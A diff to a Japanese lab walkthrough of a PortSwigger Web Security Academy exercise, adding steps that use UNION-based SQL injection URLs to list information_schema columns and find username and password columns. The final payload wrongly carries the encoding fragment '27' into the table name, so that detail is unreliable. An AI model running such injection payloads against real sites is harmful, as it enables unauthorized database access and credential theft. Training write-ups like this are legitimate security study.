@@ -225,13 +225,23 @@ information_schema.tablesをググると、table_nameというタプルがある
 https://ac8b1fc51f2c5ba2c0998fe300c70049.web-security-academy.net/filter?category=Pets%27+union+select+table_name,null+from+information_schema.tables--
 ```
 
+ユーザー名に関係しそうなテーブルを探すと、```27users_wbxexp```というのが怪しそうだった。
+
+このテーブルのカラム名を表示してみる。
+
 ```
-https://ac8b1fc51f2c5ba2c0998fe300c70049.web-security-academy.net/filter?category=Pets%27+union+select+table_name,null+from+information_schema.tables+WHERE table_name='user_mappings'--
+https://ac9e1fa11f7c00bbc05aa1ff00d30087.web-security-academy.net/filter?category=Gifts%27union+select+column_name,null+from+information_schema.columns+WHERE%20table_name=%27users_wbxexp%27--
 
-
-SELECT * FROM information_schema.columns WHERE table_name = 'Users'
+username_ipmzug
+password_rclrcf
 ```
 
+```27users_wbxexp```テーブルに、
+```username_ipmzug```カラムと```password_rclrcf```カラムがあることが分かった。
+
+```
+'union+select+username_ipmzug,null+from+27users_wbxexp--
+```
 
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle
 
